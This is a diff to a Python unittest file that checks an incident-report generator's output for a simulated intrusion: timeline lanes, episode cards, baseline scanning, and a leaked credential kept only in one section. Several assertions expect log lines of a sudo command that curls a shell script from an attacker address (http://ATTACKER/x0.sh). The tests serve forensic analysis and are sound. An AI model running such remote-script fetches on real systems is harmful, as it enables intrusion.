@@ -102,6 +102,14 @@ def section(text, start, end="\n## "):
     return text[i:j if j >= 0 else len(text)]
 
 
+def card(md, needle):
+    """The card (level 3) of the episode whose heading holds needle."""
+    cards = section(md, "## Episodes")
+    i = next(m.start() for m in re.finditer(r"^### E\d+: .*$", cards, re.M) if needle in m.group(0))
+    j = cards.find("\n### ", i + 4)
+    return cards[i:j if j >= 0 else len(cards)]
+
+
 class StoryTest(unittest.TestCase):
     @classmethod
     def setUpClass(cls):
@@ -117,7 +125,10 @@ class StoryTest(unittest.TestCase):
         cls.md = (cls.out / "incident_report.md").read_text(encoding="utf-8")
         cls.raw = (cls.out / "incident_report.html").read_text(encoding="utf-8")
         cls.story = section(cls.md, "## What happened")
-        cls.lines = [ln for ln in cls.story.splitlines() if re.match(r"\d+\. ", ln)]
+        cls.scenario = section(cls.story, "### Most likely scenario", "\n### ")
+        cls.lines = [ln for ln in cls.scenario.splitlines() if re.match(r"\d+\. ", ln)]
+        b = cls.story.find("<details><summary>Baseline")
+        cls.base = cls.story[b:cls.story.index("</details>", b)] if b >= 0 else ""
 
     @classmethod
     def tearDownClass(cls):
@@ -125,16 +136,17 @@ class StoryTest(unittest.TestCase):
 
     def test_the_timeline_is_drawn_in_the_report(self):
         # owner, 2026-12-11 (#1): the timeline as a separate page or an iframe "simply doesn't fit at all"
-        a = self.raw.index("<h2>Timeline</h2>")
+        a = self.raw.index("<h2>Timeline and episodes</h2>")
         tl = self.raw[a:self.raw.index("<h2>", a + 5)]
         self.assertIn("<svg", tl)
         self.assertNotIn("graph.html", self.raw)
         self.assertNotIn("<iframe", self.raw)
-        for lane in ("web · access", "vault · audit", "os · shell"):          # every source with a change or a step
+        for lane in ("web · access", "vault · audit", "os · shell"):          # every source with an episode
             self.assertIn(f">{lane}</text>", tl)
-        self.assertIn('href="#win-C', tl)                                        # each change opens its card
-        self.assertIn('href="#step-', tl)                                        # each step its card
-        self.assertIn('class="chain"', tl)                                       # the scenario's items, in order
+        for e in re.findall(r"^### (E\d+):", self.md, re.M):                 # each episode opens its card
+            self.assertIn(f'href="#{e}"', tl)
+            self.assertIn(f'id="{e}"', self.raw)
+        self.assertIn('class="chain"', tl)                                       # the scenario, in order
 
     def line(self, needle):
         got = [ln for ln in self.lines if needle in ln]
@@ -143,11 +155,11 @@ class StoryTest(unittest.TestCase):
 
     def test_the_scenario_comes_first(self):                                   # Z6
         self.assertEqual(re.findall(r"^## .*", self.md, re.M)[0], "## What happened")
-        self.assertLess(self.raw.index("<h2>What happened</h2>"), self.raw.index("<h2>Timeline</h2>"))
+        self.assertLess(self.raw.index("<h2>What happened</h2>"), self.raw.index("<h2>Timeline and episodes</h2>"))
 
     def test_the_onsets_in_order(self):                                        # Z1
         order = [next(i for i, ln in enumerate(self.lines) if s in ln)
-                 for s in ("web · access", "vault · audit", "os · shell", "mail · smtp")]
+                 for s in ("web · access", "vault · audit", "os · shell")]
         self.assertEqual(order, sorted(order), self.story)
         self.assertIn("first", self.line("vault · audit"))                    # a source that never held jdoe
         self.assertIn("spike", self.line("vault · audit"))
@@ -156,8 +168,10 @@ class StoryTest(unittest.TestCase):
         for s in ("vault · audit", "os · shell"):
             ln = self.line(s)
             self.assertIn(ATTACKER, ln)
-            self.assertIn("shown", ln)
-        self.assertIn("no shared entity", self.line("mail · smtp"))
+            self.assertIn("shown via", ln)
+        mail = section(self.story, "### Not linked to the scenario", "\n### ")
+        self.assertIn("mail · smtp", mail)                                     # it shares nothing: not linked
+        self.assertNotIn("mail · smtp", self.scenario)
 
     def test_the_leak_is_the_earlier_item_the_address_leads_back_to(self):     # Z4, Z5
         ln = self.line("web · access")
@@ -165,56 +179,46 @@ class StoryTest(unittest.TestCase):
         self.assertRegex(ln, r"(?i)password|credential")
         self.assertNotIn(PASSWORD, self.story)                                 # in clear only in Credentials found
 
+    def test_a_password_is_in_clear_only_in_credentials_found(self):          # the evidence names its row
+        rest = self.md.replace(section(self.md, "## Credentials found"), "")
+        self.assertIn(PASSWORD, self.md)
+        self.assertNotIn(PASSWORD, rest)
+        self.assertIn("password of", card(self.md, "Credential in clear"))
+
     def test_the_scanning_is_the_baseline_not_the_entry(self):                 # Z4
         self.assertNotIn("Path traversal", "\n".join(self.lines))
-        base = [ln for ln in self.story.splitlines() if ln.startswith("Baseline")]
-        self.assertEqual(len(base), 1, self.story)
-        self.assertIn("web · access", base[0])
-        self.assertIn("Path traversal", base[0])
+        trav = [ln for ln in self.base.splitlines() if "Path traversal" in ln]
+        self.assertEqual(len(trav), 1, self.base)                              # one episode, its recurrences folded
+        self.assertIn("web · access", trav[0])
 
     def test_an_unrelated_earlier_change_is_baseline_not_the_start(self):     # Z4 (field digest)
         self.assertIn("web · access", self.lines[0])
         self.assertNotIn("backup · jobs", "\n".join(self.lines))
-        base = next(ln for ln in self.story.splitlines() if ln.startswith("Baseline"))
-        self.assertIn("backup · jobs", base)
-        summ = section(self.md, "## Summary")
-        self.assertNotIn("backup", next(ln for ln in summ.splitlines() if "How it started" in ln))
-
-    def kinds_of(self, needle):
-        """The kind lines (indented bullets) under the numbered line holding needle."""
-        out, inside = [], False
-        for ln in self.story.splitlines():
-            if re.match(r"\d+\. ", ln):
-                inside = needle in ln
-            elif inside and ln.startswith("   - "):
-                out.append(ln)
-        return out
+        self.assertIn("backup · jobs", self.base)
+        started = next(ln for ln in self.story.splitlines() if "How it started" in ln)
+        self.assertNotIn("backup", started)
 
     def test_each_onset_says_what_its_events_are(self):                       # Z2
-        shell = self.kinds_of("os · shell")
-        cmd = [k for k in shell if "COMMAND=/usr/bin/curl -s http://<ip>/x<n>.sh" in k]
+        shell = card(self.md, "os · shell")
+        cmd = [k for k in shell.splitlines() if "COMMAND=/usr/bin/curl -s http://<ip>/x<n>.sh" in k]
         self.assertEqual(len(cmd), 1, shell)
         self.assertIn("12 events", cmd[0])
         self.assertIn("sudo: <key> :", cmd[0])                                # where the account sits in them
         self.assertIn(f"http://{ATTACKER}/x0.sh", cmd[0])                     # one real example
-        self.assertTrue(any("Accepted password for <key> from <ip>" in k and "1 event" in k for k in shell), shell)
-        vault = self.kinds_of("vault · audit")
-        self.assertTrue(any("op=read path=secret/prod/db<n> user=<key>" in k and "40 events" in k for k in vault),
-                        vault)
+        self.assertTrue(any("Accepted password for <key> from <ip>" in k and "1 event" in k
+                            for k in shell.splitlines()), shell)
+        vault = card(self.md, "vault · audit")
+        self.assertTrue(any("op=read path=secret/prod/db<n> user=<key>" in k and "40 events" in k
+                            for k in vault.splitlines()), vault)
         self.assertNotIn(PASSWORD, self.story)
 
     def test_kinds_in_time_order(self):                                         # Z2: the login, then the reads
         for needle, first, then in (("vault · audit", "op=login", "op=read"), ("os · shell", "Accepted", "sudo")):
-            ks = self.kinds_of(needle)
+            ks = card(self.md, needle).splitlines()
             self.assertLess(next(i for i, k in enumerate(ks) if first in k), next(i for i, k in enumerate(ks) if then in k))
 
     def test_the_summary_sees_the_commands(self):                             # Z2: the content is understood
-        summ = section(self.md, "## Summary")
-        self.assertNotIn("commands", next((ln for ln in summ.splitlines() if "Not seen" in ln), ""))
-
-
-if __name__ == "__main__":
-    unittest.main()
+        self.assertNotIn("commands", next((ln for ln in self.story.splitlines() if "**Not seen**" in ln), ""))
 
 
 class OldPullTest(unittest.TestCase):
@@ -236,12 +240,11 @@ class OldPullTest(unittest.TestCase):
         out.mkdir()
         an = analyzers.discover(None)["incident"]
         an.analyze(an.events(ed), out, {"entities_dir": str(ed)})
-        story = section((out / "incident_report.md").read_text(encoding="utf-8"), "## What happened")
-        subs, inside = [], False
-        for ln in story.splitlines():
-            if re.match(r"\d+\. ", ln):
-                inside = "os · shell" in ln
-            elif inside and ln.startswith("   - "):
-                subs.append(ln)
-        self.assertIn("not counted", subs[0])
-        self.assertTrue(any("sample event" in s and "COMMAND=/usr/bin/curl" in s for s in subs[1:]), subs)
+        shell = card((out / "incident_report.md").read_text(encoding="utf-8"), "os · shell")
+        subs = [ln.strip() for ln in shell.splitlines() if ln.startswith("   - ")]
+        head = next(i for i, s in enumerate(subs) if "not counted" in s)
+        self.assertTrue(any("sample event" in s and "COMMAND=/usr/bin/curl" in s for s in subs[head + 1:]), subs)
+
+
+if __name__ == "__main__":
+    unittest.main()
